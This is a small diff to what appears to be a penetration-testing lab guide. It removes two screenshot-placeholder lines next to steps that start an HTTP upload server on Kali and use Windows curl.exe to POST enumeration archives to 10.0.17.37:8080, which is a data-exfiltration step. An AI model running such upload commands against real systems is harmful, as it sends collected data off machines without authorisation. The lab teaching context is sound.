@@ -502,8 +502,6 @@ cd ~/Desktop
 uploadserver 8080
 ```
 
-**Screenshot Placeholder:** HTTP upload server running on Kali
-
 ---
 
 #### 2. Upload the Archives from Windows
@@ -517,7 +515,6 @@ curl.exe -X POST http://10.0.17.37:8080/upload -F "files=@C:\temp\enum_stage3.zi
 curl.exe -X POST http://10.0.17.37:8080/upload -F "files=@C:\temp\enum_stage4.cab"
 ```
 
-**Screenshot Placeholder:** Windows HTTP POST upload commands
 
 ---
 
